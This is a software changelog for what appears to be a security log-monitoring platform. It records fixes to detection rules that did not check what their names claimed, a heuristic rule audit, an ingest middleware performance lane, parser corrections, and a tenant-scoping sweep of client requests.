+rows in Execution History.
+
+## [2.1047.0] - 2026-08-19
+
+### Fixed — four rules that never performed the check their own name advertises
+
+This defect class had turned up in every sweep so far and always **by
+accident**: "Windows Event 4625 - Account Lockout Spike" matched 4625, a logon
+failure, not the 4740 lockout its name claims. "Database Schema Modification in
+Production" read no environment. Finding them one at a time was luck, so this
+release checked every rule name against what the rule actually does.
+
+**`Azure Storage Container Made Public`** had one condition — `action contains
+"SetContainerACL"` — and no test that the ACL became public. Setting a container
+to `off` is the **hardening** action, and it raised a CRITICAL. Same inversion
+that made `securityContext.privileged=false` alert last release.
+
+**`Azure AD Privileged Role Assigned`** had one condition — `action contains
+"Add member to role"` — and no test that the role is privileged. Adding somebody
+to Message Center Reader or Reports Reader paged at CRITICAL. It now names the
+roles Entra itself treats as privileged, including `Company Administrator`,
+which is the directory's internal spelling for Global Administrator and the one
+that actually appears in the audit record.
+
+**`Admin Account Created Outside Business Hours`** read no clock. It fired on
+every privileged account creation at any hour. It now uses the same hour range
+its sibling `Sensitive File Access After Business Hours` already proves —
+19:00–06:59 out of the message timestamp. Approximate by nature, and far better
+than a name that promises a check and performs none.
+
+**`Phishing Link Clicked - Multiple Users`** counted three *clicks* on one URL,
+so one person clicking the same link three times satisfied a rule whose name and
+alert title both say "Multiple Users". It counts distinct users now — one person
+clicking three times is one person being careless; three people clicking is a
+campaign landing.
+
+### Added — `npm run rules:promises`, deliberately not a gate
+
+`tools/rule-promise-audit.mjs` checks seven promises a rule name can make — a
+clock, an environment, a count above one, an external scope, the event id in its
+own name, a privileged principal, a distinct-entity count — against the rule's
+conditions, threshold and fields.
+
+**It reports; it does not gate, and that is the honest call.** Name-matching is
+a heuristic and its false positives are structural. The first run flagged 33
+rules. `Sensitive File Access After Business Hours` was one of them — until the
+check learned that an off-hours test is an hour-*range* regex, not the word
+"hour". `GCP Cloud Storage Bucket Made Public` was another — until it learned
+that a cloud rule expresses "public" as `allUsers`, not as the word. A third
+batch disappeared once escaped `\b` was stripped before probing for `admin`,
+because `\badmin` in the JSON puts a literal `b` in front of the word. Teaching
+the check the real forms took the list from 33 to 14, and the remainder still
+contains some. Gating on something that soft would mean contorting good rules or
+switching the check off, so it prints leads and a human decides.
+
+### Also — two audits that came back clean
+
+A **negation efficacy** sweep asked whether each rule's scoping guard actually
+suppresses anything, given that positives search message + raw line while
+negations read the parsed message alone. Ten negations exist across 1,651 rules;
+seven suppress something and **none** is inert. Worth recording that the library
+barely uses scoping guards at all.
+
+An **unbounded-bridge** sweep over 1,332 permuted benign records found **zero**
+rules that fire on a reordered record they do not fire on as written. That class
+is closed.
+
+### Measurements
+
+| gate | before | after |
+|---|---|---|
+| detection efficacy | 443 / 443 | **443 / 443** |
+| false-positive rate | 0.00% | **0.00%** (311 → 314 templates) |
+| rules missing their own check | *unmeasured* | **14**, reported not gated |
+| inert negations | *unmeasured* | **0 of 10** |
+| unbounded bridges | 0 | **0** |
+| alert multiplicity | 1.45 mean / 397 detected | **1.45 mean / 397 detected** |
+| rule reachability | 1,651 / 1,651 | **1,652 / 1,652** |
+| regression invariants | 3,047 | **3,053** |
+
+Read before quoting: the promise audit is name-matching and the 14 remaining
+leads include false positives of exactly the kinds named above. 1,254 rules
+(75.9%) remain UNTESTED — nothing has reached them, which is unexamined, not
+passing.
+
+## [2.1046.0] - 2026-08-19
+
+### Performance — a middleware fast lane for machine ingest (sessions, passport and compression skipped where they are provably inert)
+
+A CPU profile of a health-only load — the middleware stack in isolation, no
+auth, no pipeline — showed where the ~0.9 ms-per-request floor lived:
+`passport.initialize` (top user-code entry), `express-session`, and
+compression's per-request response wrapping, plus the GC churn of their
+allocations. None of the three has any effect on a machine-ingest request:
+those paths authenticate by TOKEN on every request (HEC token resolver /
+`resolveIngestAuth`), never carry a cookie, and answer ~60 bytes of JSON —
+far under compression's own 1 KB threshold, so it wrapped every response to
+compress none of them.
+
+`server/index.ts` now defines a **fast lane** (`FAST_LANE_PREFIXES`) routed
+around exactly those three middlewares:
+
+- **On the lane:** `/services/collector`, `/api/hec`, `/api/agents/logs`,
+  `/api/logs/ingest`, `/api/otlp` and the OTLP aliases
+  (`/v1/{logs,metrics,traces}`, `/api/v1/{logs,metrics,traces}`), and the
+  health probes (`/health`, `/ready`, `/alive` and their `/api` twins) — the
+  other high-rate cookie-less callers.
+- **Deliberately OFF the lane:** `/api/siem/logs/ingest` — the one ingest
+  route that authenticates by browser session (`isAuthenticated`) — and
+  everything else under `/api`. Each lane member was verified per route to
+  read neither `req.session` nor `req.user` nor `req.isAuthenticated()`.
+- **Not skipped anywhere:** securityHeaders, requestId, the NUL-strip,
+  sanitizeBody, path-traversal and SQL-injection checks, and the license
+  gate all still run on the lane. This is a performance carve-out, not a
+  security one.
+
+Measured live (same 4 vCPU dev VM, single ingest worker):
+
+| scenario | before | after |
+|---|---|---|
+| health round-trip floor | 1,062 req/s | **1,774 req/s (+67%)** |
+| PAN-OS single-event ingest (Panorama's real pattern) | 404 req/s | **~583 req/s (+45%)** |
+| PAN-OS CSV 100-line batches | — | 1,446 events/s (within recent-run band) |
+
+Cumulative across this session's four ingest passes (universal collector →
+ingest auth cache → audit/SQLi Buffer guards → this): single-event ingest
+**254 → 583 req/s (+130%)** on one worker.
+
+Live behavior checks on the booted server: HEC ingest answers 200 with
+parsed columns; `POST /api/siem/logs/ingest` without a session still 401s
+cleanly (passport ran — the route is off the lane); the login endpoint still
+serves the full session stack.
+
+- Verified: `tests/ingest-fast-lane.test.ts` — **20/20**, wired into CI —
+  pins the lane's exact membership (an unreviewed prefix added to the list
+  FAILS the build, with the instruction that widening the lane means first
+  proving the new path never reads the session), that only
+  session/passport/compression are skipped, that every security middleware
+  still runs globally, and that `/api/siem/logs/ingest` keeps
+  `isAuthenticated`.
+- Regression: security-regression, session-policy (24/24), smoke,
+  repo-integrity, hec-universal-formats (44/44) — all green; `tsc --noEmit`
+  clean.
+
+## [2.1045.0] - 2026-08-19
+
+### Parsers
+- **QRadar offenses no longer carry a derived verdict.** A QRadar offense is a correlation result; the product enforces nothing at the point the record describes. The parser computed allow/deny from the offense **magnitude** and filed every CLOSED offense as `allow` — which reads as "this was permitted". This **reverses a deliberate earlier decision** in this repo, whose stated justification was that shipped rules key on `action`; the library's one QRadar rule keys on `message`, so nothing shipped depended on it. Block 3u now asserts the corrected semantics, and the distinction that actually matters — a settled case must not read like a live one — is carried by the disposition field. (A first attempt to put `status` in `action` was worse: "OPEN" normalises to `allow` at the choke point.)
+- **Oracle OCI** filed every successful call as `allow`, which said nothing a rule could use and hid the thing that mattered: a `DELETE` of an IAM user reported `action: allow`, so a rule looking for user deletion could not see it. The operation is now the action, as in the CloudTrail parser; a genuine 401/403 keeps its deny. Its message also printed `principal=` empty, reading `principalId` where OCI sends `principalName`.
+- **Symantec DLP filed as Symantec Endpoint Protection.** They are different products and the bare word "Symantec" claimed it, so a DLP incident blocking 4,210 credit-card numbers on their way to a personal mailbox became an EDR record with the raw line as its message and no verdict — although the record says `Blocked=Yes`. Once routed correctly, the DLP parser had to be taught that `Blocked=Yes` *is* its enforcement, and to name the policy, rule, match count and file.
+- **Proofpoint** keeps its whole record under `filter` and `msg.header`; the generic summariser printed the envelope instead, so a REJECTED impostor mail read as an unremarkable entry at `info` with no verdict and no connecting address.
+
+### Known gap, recorded rather than half-built
+- Zscaler ZPA, Cloudflare Access, HashiCorp Consul intentions and Microsoft Defender for Cloud each **have** a parser, and every one is syslog-only, so their JSON reaches the generic handler unparsed — a ZPA policy denial to a production database, a refused Access login to an admin host from a contractor abroad, a denied service-mesh intention, and an RDP brute-force alert. Four new parsers plus their dispatch sites is its own change. `OPEN_CEILING` rises 0 → 1, which is exactly what that ratchet exists to force: new debt should be a decision.
+
+### A negative result worth recording
+- A scan for dispatch pre-filters stricter than the parser they guard flagged 31 sites. Every one turned out to be an artifact of probing with a single literal in isolation — real records carry the *other* alternatives in each guard, so all 18 attempted fixes were inert and were reverted rather than shipped. The hazard is real (it is how Meraki and Radware hid last release) but it does not currently recur, and gate 3bl already covers it.
+
+### Tests
+- Gates **3bn** and **3bo** pin the five behaviours; **3u** records the reversal and why.
+- Defect ledger: 123 fixed, 1 open, 3 dismissed of 127 confirmed.
+
 ## [2.1044.0] - 2026-08-19
 
 **28 pages asked the server about the wrong tenant, and every request succeeded.** A superadmin picks which tenant they are looking at; that choice travels as the `X-Selected-Tenant` header, which `apiRequest`/`apiJson`/`getQueryFn` all attach and a bare `fetch()` does not. With no header, `enforceTenantIsolation` falls back to whatever tenant the **session** belongs to — so the shell named the selected customer while the panel underneath rendered the operator's own records. Nothing failed. Nothing warned. An analyst reads "no offenses here" off a page that never asked about *here*. This sweep closes every remaining raw call: **28 sites converted to `apiRequest`** — offense timelines, entity dossiers, artifacts, notes, attachments, AI summaries, kill chains, attack paths, MISP browse/import, UEBA peer-comparison and entity-timeline, clustered alerts, dashboard widgets, SAML status, executive reports, the forensic export — and **9 that are correctly raw** (a tolerated miss must not become a thrown error; `apiRequest` JSON-stringifies its body, which would destroy a multipart upload) now carry a new exported `tenantHeaders()` that routes through the same `withTenantHeader`, so there is one source of truth. Eight calls stay unscoped **on purpose**, each for a stated reason re-checked by the gate: the three pre-session login endpoints, two logouts, two static world-atlas assets, and the federated-search health probe — which reaches a **remote node the operator typed in**, where sending our tenant id would leak it to a third-party host. The conversions are behaviour-preserving by construction: `apiRequest` returns the `Response` untouched, so `.text()`, `.blob()` and `X-Total-Count` reads still work, and it already throws on non-2xx with the server's own message — which is what nine hand-rolled `if (!res.ok)` blocks were doing by hand. They also inherit the request timeout the raw sites never had, so a backend that accepts a connection and never answers can no longer spin one of these panels forever. `tests/b47-tenant-scoped-fetch.test.ts` (23 assertions) walks the whole of `client/src`, resolves each `fetch(` call by paren balance, and fails on any `/api` call without `tenantHeaders()` — verified by mutation: removing the header from one UEBA read fails the gate at `ueba.tsx:579`. The eight exceptions are re-probed too, so the allowlist cannot rot into a rubber stamp. Invariant 207 now asserts the forensic export's *property* — POST, body read as a blob — rather than one spelling of the call. Gate 3,039 → **3,047**; tsc clean; client build green.
